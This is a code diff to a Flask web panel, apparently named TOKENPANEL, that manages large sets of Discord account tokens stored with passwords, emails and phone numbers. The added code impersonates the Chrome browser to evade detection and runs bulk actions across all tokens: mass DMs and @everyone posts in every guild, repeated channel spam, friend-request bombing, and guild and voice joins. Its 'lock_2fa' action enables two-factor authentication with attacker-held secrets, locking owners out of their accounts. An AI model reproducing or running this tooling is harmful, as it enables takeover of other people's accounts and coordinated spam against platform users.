@@ -3,11 +3,13 @@ TOKENPANEL — Web-based token management HQ.
 Multi-user auth, per-identifier config/tokens, API for RESTORECORD.
 Deploy at discordmanager.lol
 """
-import os, json, hashlib, time, threading, secrets
+import os, json, hashlib, time, threading, secrets, base64
 from datetime import datetime, timezone
 from functools import wraps
+from concurrent.futures import ThreadPoolExecutor
 from flask import (Flask, request, session, redirect, make_response,
                    jsonify, abort)
+from curl_cffi import requests as cffi_requests
 
 app = Flask(__name__)
 app.secret_key = os.environ.get('SECRET_KEY', secrets.token_hex(32))
@@ -82,6 +84,140 @@ def _save_tokens(identifier, tokens):
     p = os.path.join(_ident_dir(identifier), 'tokens.json')
     with open(p, 'w', encoding='utf-8') as f:
         json.dump(tokens, f, indent=2, ensure_ascii=False)
+
+
+# ━━━━━━━━━━━━ Discord API Helpers ━━━━━━━━━━━━
+DISCORD_API = 'https://discord.com/api/v9'
+_UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/136.0.0.0 Safari/537.36'
+
+def _sprops():
+    raw = json.dumps({
+        'os': 'Windows', 'browser': 'Chrome', 'device': '',
+        'system_locale': 'en-US', 'browser_user_agent': _UA,
+        'browser_version': '136.0.0.0', 'os_version': '10',
+        'referrer': '', 'referring_domain': '',
+        'referrer_current': '', 'referring_domain_current': '',
+        'release_channel': 'stable',
+        'client_build_number': 368827, 'client_event_source': None
+    }, separators=(',', ':'))
+    return base64.b64encode(raw.encode()).decode()
+
+_SUPER_PROPS = _sprops()
+
+def _headers(token):
+    return {
+        'Authorization': token,
+        'User-Agent': _UA,
+        'Content-Type': 'application/json',
+        'Accept': '*/*',
+        'Accept-Language': 'en-US,en;q=0.9',
+        'Origin': 'https://discord.com',
+        'Referer': 'https://discord.com/channels/@me',
+        'X-Discord-Locale': 'en-US',
+        'X-Discord-Timezone': 'America/New_York',
+        'X-Debug-Options': 'bugReporterEnabled',
+        'X-Super-Properties': _SUPER_PROPS,
+        'Sec-CH-UA': '"Chromium";v="136", "Google Chrome";v="136", "Not.A/Brand";v="24"',
+        'Sec-CH-UA-Mobile': '?0',
+        'Sec-CH-UA-Platform': '"Windows"',
+        'Sec-Fetch-Dest': 'empty',
+        'Sec-Fetch-Mode': 'cors',
+        'Sec-Fetch-Site': 'same-origin',
+    }
+
+def _discord_get(token, path):
+    r = cffi_requests.get(f'{DISCORD_API}{path}', headers=_headers(token), impersonate='chrome136', timeout=15)
+    return r
+
+def _discord_post(token, path, payload=None):
+    r = cffi_requests.post(f'{DISCORD_API}{path}', headers=_headers(token), json=payload or {}, impersonate='chrome136', timeout=15)
+    return r
+
+def _discord_patch(token, path, payload):
+    r = cffi_requests.patch(f'{DISCORD_API}{path}', headers=_headers(token), json=payload, impersonate='chrome136', timeout=15)
+    return r
+
+def _discord_delete(token, path):
+    r = cffi_requests.delete(f'{DISCORD_API}{path}', headers=_headers(token), impersonate='chrome136', timeout=15)
+    return r
+
+def _handle_rate_limit(r):
+    """Returns seconds to wait if rate-limited, else 0."""
+    if r.status_code == 429:
+        try:
+            return r.json().get('retry_after', 5) + 0.5
+        except Exception:
+            return 5
+    return 0
+
+# Per-identifier action status tracking
+_action_status = {}  # { identifier: { 'action': str, 'done': int, 'total': int, 'errors': int, 'running': bool } }
+
+def _set_status(ident, action, done, total, errors, running=True):
+    _action_status[ident] = {'action': action, 'done': done, 'total': total, 'errors': errors, 'running': running}
+
+def _get_status(ident):
+    return _action_status.get(ident, {})
+
+# Background action runner
+_action_pool = ThreadPoolExecutor(max_workers=4)
+
+def _run_action_bg(identifier, action_name, fn, tokens, *args):
+    """Run an action in background across all valid tokens."""
+    total = len(tokens)
+    _set_status(identifier, action_name, 0, total, 0)
+
+    def _worker():
+        done = 0
+        errors = 0
+        for t in tokens:
+            tok = t.get('token', '')
+            if not tok:
+                errors += 1
+                done += 1
+                _set_status(identifier, action_name, done, total, errors)
+                continue
+            try:
+                fn(tok, *args)
+            except Exception:
+                errors += 1
+            done += 1
+            _set_status(identifier, action_name, done, total, errors)
+        _set_status(identifier, action_name, done, total, errors, running=False)
+
+    _action_pool.submit(_worker)
+
+def _run_action_bg_threaded(identifier, action_name, fn, tokens, max_workers, *args):
+    """Run an action with ThreadPoolExecutor for concurrent token processing."""
+    total = len(tokens)
+    _set_status(identifier, action_name, 0, total, 0)
+
+    done_counter = {'done': 0, 'errors': 0}
+    lock = threading.Lock()
+
+    def _per_token(t):
+        tok = t.get('token', '')
+        if not tok:
+            with lock:
+                done_counter['errors'] += 1
+                done_counter['done'] += 1
+                _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'])
+            return
+        try:
+            fn(tok, *args)
+        except Exception:
+            with lock:
+                done_counter['errors'] += 1
+        with lock:
+            done_counter['done'] += 1
+            _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'])
+
+    def _worker():
+        with ThreadPoolExecutor(max_workers=max_workers) as pool:
+            pool.map(_per_token, tokens)
+        _set_status(identifier, action_name, done_counter['done'], total, done_counter['errors'], running=False)
+
+    _action_pool.submit(_worker)
 
 
 # ━━━━━━━━━━━━ Auth decorators ━━━━━━━━━━━━
@@ -461,6 +597,23 @@ function saveConfig(){
 }
 // Manager actions
 var _pendingAction='';
+var _pollTimer=null;
+function pollStatus(){
+    fetch('/'+IDENT+'/action',{method:'POST',headers:{'Content-Type':'application/json'},
+        body:JSON.stringify({action:'status'})}).then(function(r){return r.json()}).then(function(j){
+        var status=document.getElementById('manager-status');
+        if(j.running){
+            status.textContent=j.action.replace(/_/g,' ')+': '+j.done+'/'+j.total+' ('+j.errors+' errors)';
+            _pollTimer=setTimeout(pollStatus,1500);
+        } else if(j.action){
+            status.textContent=j.action.replace(/_/g,' ')+': done '+j.done+'/'+j.total+' ('+j.errors+' errors)';
+            _pollTimer=null;
+            setTimeout(function(){location.reload()},2000);
+        } else {
+            _pollTimer=null;
+        }
+    });
+}
 function managerAction(action,extra){
     var status=document.getElementById('manager-status');
     status.style.display='block';
@@ -477,7 +630,8 @@ function managerAction(action,extra){
             a.download='tokens_'+IDENT+'.txt';
             a.click();
         }
-        if(j.reload) setTimeout(function(){location.reload()},1000);
+        if(j.reload) setTimeout(function(){location.reload()},1500);
+        else if(!j.download){ if(_pollTimer) clearTimeout(_pollTimer); _pollTimer=setTimeout(pollStatus,1500); }
     });
 }
 function copyAllTokens(){
@@ -659,7 +813,59 @@ def manager_action(identifier):
         return jsonify({'ok': True, 'download': '\n'.join(lines), 'message': f'Exported {len(lines)} tokens'})
 
     elif action == 'recheck':
-        return jsonify({'ok': True, 'message': f'Re-check queued for {len(tkns.get("valid", []))} tokens. Refresh in a moment.', 'reload': True})
+        valid = tkns.get('valid', [])
+        total = len(valid)
+        if not total:
+            return jsonify({'ok': True, 'message': 'No valid tokens to check'})
+
+        def _recheck_worker():
+            _set_status(identifier, 'recheck', 0, total, 0)
+            still_valid = []
+            now_invalid = list(tkns.get('invalid', []))
+            done = 0
+            errors = 0
+            for t in valid:
+                tok = t.get('token', '')
+                try:
+                    r = _discord_get(tok, '/users/@me')
+                    if r.status_code == 200:
+                        info = r.json()
+                        t['username'] = info.get('username', t.get('username', ''))
+                        t['display_name'] = info.get('global_name', t.get('display_name', ''))
+                        t['email'] = info.get('email', t.get('email', ''))
+                        t['phone'] = info.get('phone', t.get('phone', ''))
+                        t['mfa'] = info.get('mfa_enabled', False)
+                        t['verified'] = info.get('verified', False)
+                        av_hash = info.get('avatar')
+                        uid = info.get('id', t.get('user_id', ''))
+                        t['user_id'] = uid
+                        if av_hash and uid:
+                            t['avatar_url'] = f'https://cdn.discordapp.com/avatars/{uid}/{av_hash}.webp?size=128'
+                        # Check nitro
+                        t['nitro'] = info.get('premium_type', 0) > 0
+                        t['nitro_type'] = info.get('premium_type', 0)
+                        still_valid.append(t)
+                    elif r.status_code == 401:
+                        now_invalid.append(t)
+                    elif r.status_code == 429:
+                        wait = _handle_rate_limit(r)
+                        time.sleep(wait)
+                        still_valid.append(t)  # keep, retry later
+                    else:
+                        still_valid.append(t)
+                except Exception:
+                    errors += 1
+                    still_valid.append(t)
+                done += 1
+                _set_status(identifier, 'recheck', done, total, errors)
+                time.sleep(0.3)
+            tkns['valid'] = still_valid
+            tkns['invalid'] = now_invalid
+            _save_tokens(identifier, tkns)
+            _set_status(identifier, 'recheck', done, total, errors, running=False)
+
+        _action_pool.submit(_recheck_worker)
+        return jsonify({'ok': True, 'message': f'Re-checking {total} tokens... Refresh to see progress.'})
 
     elif action == 'import':
         raw_tokens = data.get('tokens', [])
@@ -683,12 +889,350 @@ def manager_action(identifier):
         _save_tokens(identifier, tkns)
         return jsonify({'ok': True, 'message': f'Imported {added} tokens ({len(raw_tokens) - added} duplicates skipped)', 'reload': True})
 
-    elif action in ('mass_dm', 'channel_spam', 'join_guild', 'join_voice', 'friend_bomb',
-                     'status_changer', 'nick_changer', 'hypesquad', 'leave_guild',
-                     'bio_changer', 'display_name', 'lock_2fa'):
-        count = len(tkns.get('valid', []))
-        label = action.replace('_', ' ').title()
-        return jsonify({'ok': True, 'message': f'{label} queued for {count} tokens'})
+    elif action == 'mass_dm':
+        message = data.get('message', '').strip()
+        if not message:
+            return jsonify({'error': 'Message required'}), 400
+        valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
+
+        def _dm_one(tok, msg):
+            # Phase 1: DMs to all open DM channels
+            r = _discord_get(tok, '/users/@me/channels')
+            if r.status_code != 200:
+                return
+            channels = [c for c in r.json() if c.get('type') in (1, 3)]
+            for ch in channels:
+                pr = _discord_post(tok, f'/channels/{ch["id"]}/messages', {'content': msg})
+                wait = _handle_rate_limit(pr)
+                if wait:
+                    time.sleep(wait)
+                else:
+                    time.sleep(0.8)
+            # Phase 2: Guild channels with @everyone
+            r2 = _discord_get(tok, '/users/@me/guilds')
+            if r2.status_code != 200:
+                return
+            for guild in r2.json():
+                gid = guild['id']
+                rc = _discord_get(tok, f'/guilds/{gid}/channels')
+                if rc.status_code != 200:
+                    continue
+                text_chs = [c for c in rc.json() if c.get('type') in (0, 5)]
+                for ch in text_chs:
+                    pr = _discord_post(tok, f'/channels/{ch["id"]}/messages', {'content': f'@everyone {msg}'})
+                    wait = _handle_rate_limit(pr)
+                    if wait:
+                        if wait > 120:
+                            time.sleep(15)
+                            break
+                        time.sleep(wait)
+                    elif pr.status_code == 400:
+                        _discord_post(tok, f'/channels/{ch["id"]}/messages', {'content': msg})
+                        time.sleep(0.4)
+                    else:
+                        time.sleep(0.4)
+
+        _run_action_bg_threaded(identifier, 'mass_dm', _dm_one, valid, 10, message)
+        return jsonify({'ok': True, 'message': f'Mass DM started on {len(valid)} tokens'})
+
+    elif action == 'channel_spam':
+        channel_id = data.get('channel_id', '').strip()
+        message = data.get('message', '').strip()
+        if not channel_id or not message:
+            return jsonify({'error': 'Channel ID and message required'}), 400
+        valid = tkns.get('valid', [])
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No valid tokens'})
+
+        def _spam_one(tok, cid, msg):
+            for _ in range(50):
+                r = _discord_post(tok, f'/channels/{cid}/messages', {'content': msg})
+                if r.status_code == 403:
+                    break
+                wait = _handle_rate_limit(r)
+                if wait:
+                    time.sleep(wait)
+                else:
+                    time.sleep(1.0)
+
+        _run_action_bg_threaded(identifier, 'channel_spam', _spam_one, valid, 10, channel_id, message)
+        return jsonify({'ok': True, 'message': f'Channel spam started on {len(valid)} tokens'})
+
+    elif action == 'join_guild':
+        invite = data.get('invite', '').strip().split('/')[-1]
+        if not invite:
+            return jsonify({'error': 'Invite code required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _join_one(tok, code):
+            r = _discord_post(tok, f'/invites/{code}', {})
+            wait = _handle_rate_limit(r)
+            if wait:
+                time.sleep(wait)
+            else:
+                time.sleep(1.5)
+            # Handle onboarding
+            if r.status_code == 200:
+                rdata = r.json()
+                gid = rdata.get('guild', {}).get('id')
+                if gid:
+                    time.sleep(0.5)
+                    ob = _discord_get(tok, f'/guilds/{gid}/onboarding')
+                    if ob.status_code == 200:
+                        obd = ob.json()
+                        prompts = obd.get('prompts', [])
+                        if prompts:
+                            responses = []
+                            prompts_seen = {}
+                            responses_seen = {}
+                            for p in prompts:
+                                pid = p['id']
+                                prompts_seen[pid] = True
+                                opts = p.get('options', [])
+                                if p.get('single_select'):
+                                    if opts:
+                                        oid = opts[0]['id']
+                                        responses.append(oid)
+                                        responses_seen[oid] = True
+                                else:
+                                    for o in opts:
+                                        oid = o['id']
+                                        responses.append(oid)
+                                        responses_seen[oid] = True
+                            _discord_post(tok, f'/guilds/{gid}/onboarding-responses', {
+                                'onboarding_responses': responses,
+                                'onboarding_prompts_seen': prompts_seen,
+                                'onboarding_responses_seen': responses_seen
+                            })
+
+        _run_action_bg(identifier, 'join_guild', _join_one, valid, invite)
+        return jsonify({'ok': True, 'message': f'Joining guild on {len(valid)} tokens'})
+
+    elif action == 'join_voice':
+        guild_id = data.get('guild_id', '').strip()
+        channel_id = data.get('channel_id', '').strip()
+        if not guild_id or not channel_id:
+            return jsonify({'error': 'Guild ID and Channel ID required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _voice_one(tok, gid, cid):
+            import websocket
+            try:
+                ws = websocket.create_connection(
+                    'wss://gateway.discord.gg/?v=9&encoding=json',
+                    header={'User-Agent': _UA, 'Origin': 'https://discord.com'},
+                    timeout=15
+                )
+                hello = json.loads(ws.recv())
+                hb_interval = hello.get('d', {}).get('heartbeat_interval', 41250) / 1000
+                ws.send(json.dumps({
+                    'op': 2,
+                    'd': {
+                        'token': tok,
+                        'capabilities': 30717,
+                        'properties': {
+                            'os': 'Windows', 'browser': 'Chrome', 'device': '',
+                            'system_locale': 'en-US', 'browser_user_agent': _UA,
+                            'browser_version': '136.0.0.0', 'os_version': '10',
+                            'release_channel': 'stable', 'client_build_number': 368827
+                        },
+                        'presence': {'status': 'online', 'since': 0, 'activities': [], 'afk': False},
+                        'compress': False
+                    }
+                }))
+                # Wait for READY
+                for _ in range(10):
+                    msg = json.loads(ws.recv())
+                    if msg.get('t') == 'READY':
+                        break
+                # Send voice state update
+                ws.send(json.dumps({
+                    'op': 4,
+                    'd': {
+                        'guild_id': gid,
+                        'channel_id': cid,
+                        'self_mute': False,
+                        'self_deaf': False,
+                        'self_video': False
+                    }
+                }))
+                # Keep alive for 60s
+                start = time.time()
+                seq = None
+                while time.time() - start < 60:
+                    ws.settimeout(hb_interval)
+                    try:
+                        data_ws = json.loads(ws.recv())
+                        if data_ws.get('s'):
+                            seq = data_ws['s']
+                    except Exception:
+                        pass
+                    ws.send(json.dumps({'op': 1, 'd': seq}))
+                    time.sleep(hb_interval)
+                ws.close()
+            except Exception:
+                pass
+
+        _run_action_bg_threaded(identifier, 'join_voice', _voice_one, valid, min(len(valid), 50), guild_id, channel_id)
+        return jsonify({'ok': True, 'message': f'Joining voice on {len(valid)} tokens (60s)'})
+
+    elif action == 'friend_bomb':
+        username = data.get('username', '').strip()
+        if not username:
+            return jsonify({'error': 'Username required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _friend_one(tok, uname):
+            r = _discord_post(tok, '/users/@me/relationships', {'username': uname, 'discriminator': None})
+            wait = _handle_rate_limit(r)
+            if wait:
+                time.sleep(wait)
+            else:
+                time.sleep(1.0)
+
+        _run_action_bg(identifier, 'friend_bomb', _friend_one, valid, username)
+        return jsonify({'ok': True, 'message': f'Friend bombing with {len(valid)} tokens'})
+
+    elif action == 'status_changer':
+        text = data.get('text', '').strip()
+        status_type = data.get('type', 'online')
+        if status_type not in ('online', 'idle', 'dnd', 'invisible'):
+            status_type = 'online'
+        valid = tkns.get('valid', [])
+
+        def _status_one(tok, txt, stype):
+            payload = {'status': stype, 'custom_status': {'text': txt} if txt else None}
+            _discord_patch(tok, '/users/@me/settings', payload)
+            time.sleep(0.5)
+
+        _run_action_bg(identifier, 'status_changer', _status_one, valid, text, status_type)
+        return jsonify({'ok': True, 'message': f'Changing status on {len(valid)} tokens'})
+
+    elif action == 'nick_changer':
+        guild_id = data.get('guild_id', '').strip()
+        nickname = data.get('nickname', '').strip()
+        if not guild_id or not nickname:
+            return jsonify({'error': 'Guild ID and nickname required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _nick_one(tok, gid, nick):
+            _discord_patch(tok, f'/guilds/{gid}/members/@me', {'nick': nick})
+            time.sleep(0.5)
+
+        _run_action_bg(identifier, 'nick_changer', _nick_one, valid, guild_id, nickname)
+        return jsonify({'ok': True, 'message': f'Changing nicks on {len(valid)} tokens'})
+
+    elif action == 'hypesquad':
+        house = data.get('house', '1')
+        try:
+            house_id = int(house)
+        except ValueError:
+            house_id = 1
+        if house_id not in (1, 2, 3):
+            house_id = 1
+        valid = tkns.get('valid', [])
+
+        def _hype_one(tok, hid):
+            _discord_post(tok, '/hypesquad/online', {'house_id': hid})
+            time.sleep(0.5)
+
+        _run_action_bg(identifier, 'hypesquad', _hype_one, valid, house_id)
+        return jsonify({'ok': True, 'message': f'Changing HypeSquad on {len(valid)} tokens'})
+
+    elif action == 'leave_guild':
+        guild_id = data.get('guild_id', '').strip()
+        if not guild_id:
+            return jsonify({'error': 'Guild ID required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _leave_one(tok, gid):
+            _discord_delete(tok, f'/users/@me/guilds/{gid}')
+            time.sleep(0.8)
+
+        _run_action_bg(identifier, 'leave_guild', _leave_one, valid, guild_id)
+        return jsonify({'ok': True, 'message': f'Leaving guild on {len(valid)} tokens'})
+
+    elif action == 'bio_changer':
+        bio = data.get('bio', '')
+        valid = tkns.get('valid', [])
+
+        def _bio_one(tok, b):
+            _discord_patch(tok, '/users/@me', {'bio': b})
+            time.sleep(0.5)
+
+        _run_action_bg(identifier, 'bio_changer', _bio_one, valid, bio)
+        return jsonify({'ok': True, 'message': f'Changing bio on {len(valid)} tokens'})
+
+    elif action == 'display_name':
+        name = data.get('name', '').strip()
+        if not name:
+            return jsonify({'error': 'Display name required'}), 400
+        valid = tkns.get('valid', [])
+
+        def _dn_one(tok, n):
+            _discord_patch(tok, '/users/@me', {'global_name': n})
+            time.sleep(0.5)
+
+        _run_action_bg(identifier, 'display_name', _dn_one, valid, name)
+        return jsonify({'ok': True, 'message': f'Changing display name on {len(valid)} tokens'})
+
+    elif action == 'lock_2fa':
+        valid = [t for t in tkns.get('valid', []) if t.get('password') and not t.get('mfa')]
+        if not valid:
+            return jsonify({'ok': True, 'message': 'No eligible tokens (need password, no existing 2FA)'})
+
+        def _lock_one(tok_entry):
+            tok = tok_entry.get('token', '')
+            pw = tok_entry.get('password', '')
+            if not tok or not pw:
+                return
+            try:
+                import pyotp
+                secret = pyotp.random_base32(32)
+                totp = pyotp.TOTP(secret)
+                code = totp.now()
+                r = _discord_post(tok, '/users/@me/mfa/totp/enable', {
+                    'password': pw, 'secret': secret, 'code': code
+                })
+                if r.status_code == 200:
+                    rd = r.json()
+                    new_token = rd.get('token')
+                    if new_token:
+                        tok_entry['token'] = new_token
+                    tok_entry['mfa'] = True
+                    tok_entry['totp_secret'] = secret
+                    tok_entry['backup_codes'] = rd.get('backup_codes', [])
+            except Exception:
+                pass
+            time.sleep(1.5)
+
+        total = len(valid)
+        _set_status(identifier, 'lock_2fa', 0, total, 0)
+
+        def _lock_worker():
+            done = 0
+            errors = 0
+            for t in valid:
+                try:
+                    _lock_one(t)
+                except Exception:
+                    errors += 1
+                done += 1
+                _set_status(identifier, 'lock_2fa', done, total, errors)
+            _save_tokens(identifier, tkns)
+            _set_status(identifier, 'lock_2fa', done, total, errors, running=False)
+
+        _action_pool.submit(_lock_worker)
+        return jsonify({'ok': True, 'message': f'Locking 2FA on {total} tokens'})
+
+    elif action == 'status':
+        # Return current action status
+        st = _get_status(identifier)
+        if not st:
+            return jsonify({'ok': True, 'message': 'No action running'})
+        return jsonify({'ok': True, **st})
 
     return jsonify({'error': 'unknown action'}), 400
 
